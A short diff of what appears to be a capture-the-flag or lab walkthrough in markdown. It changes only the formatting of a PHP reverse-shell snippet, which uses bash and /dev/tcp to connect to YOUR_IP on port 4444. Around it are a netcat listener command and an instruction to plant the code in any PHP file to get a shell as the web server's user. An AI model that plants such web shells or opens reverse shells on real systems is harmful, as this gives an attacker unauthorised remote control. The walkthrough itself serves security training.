@@ -10,9 +10,9 @@ F) on one terminal start listener: nc -lvnp 4444
 G) Method here we can use is 
 
      *) edit any php to execute below code so it works as reverse shell
-**<?php**
-**exec("/bin/bash -c 'bash -i >& /dev/tcp/YOUR_IP/4444 0>&1'");**
-**?>**
+<?php
+exec("/bin/bash -c 'bash -i >& /dev/tcp/YOUR_IP/4444 0>&1'");**
+?>
 
 Now you will login as user who has started http process on target machine in our example its "daemon" as user
 <img width="711" height="275" alt="image" src="https://github.com/user-attachments/assets/c5a712bc-aeb8-433a-b86a-fc37986eeafc" />
